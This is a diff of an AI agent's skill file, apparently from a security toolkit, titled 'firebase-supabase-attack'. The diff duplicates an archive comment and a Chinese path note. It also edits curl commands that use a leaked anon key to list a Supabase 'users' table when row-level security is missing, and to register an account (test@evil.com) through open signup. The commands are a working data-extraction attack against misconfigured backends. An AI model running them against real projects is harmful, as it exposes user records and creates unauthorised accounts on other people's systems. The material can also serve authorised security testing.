@@ -1,5 +1,7 @@
 <!-- archived from /root/.hermes/skills/security/firebase-supabase-attack/SKILL.md on 2026-10-21 -->
 
+<!-- archived from /root/.hermes/skills/security/firebase-supabase-attack/SKILL.md on 2026-10-21 -->
+
 ---
 name: firebase-supabase-attack
 description: Exploit Firebase/Supabase for data via JS config leak probe.
@@ -15,6 +17,9 @@ related_skills:
   - js-secrets-extraction
   - source-leak-hunt
 ---
+
+> 归档卡：原目录 `/root/.hermes/skills/security/firebase-supabase-attack`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/firebase-supabase-attack/…')`，不要相对 `references/legacy/` 解析。
+
 
 > 归档卡：原目录 `/root/.hermes/skills/security/firebase-supabase-attack`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/firebase-supabase-attack/…')`，不要相对 `references/legacy/` 解析。
 
@@ -43,12 +48,12 @@ curl --max-time 30 --connect-timeout 10 -sk "https://firestore.googleapis.com/v1
 
 # Supabase — list users table (if RLS missing)
 curl --max-time 30 --connect-timeout 10 -sk "https://PROJECT.supabase.co/rest/v1/users" \
-  -H "apikey: <REDACTED>" -H "Authorization: Bearer ANON_KEY"
+  -H "apikey: ANON_KEY" -H "Authorization: Bearer ANON_KEY"
 
 # Supabase — test signup (if open)
 curl --max-time 30 --connect-timeout 10 -sk -X POST "https://PROJECT.supabase.co/auth/v1/signup" \
-  -H "apikey: <REDACTED>" -H "Content-Type: application/json" \
-  -d '{"email":"<EMAIL-REDACTED>","password":"Test123!"}'
+  -H "apikey: ANON_KEY" -H "Content-Type: application/json" \
+  -d '{"email":"test@evil.com","password":"Test123!"}'
 ```
 
 ## Quick Reference
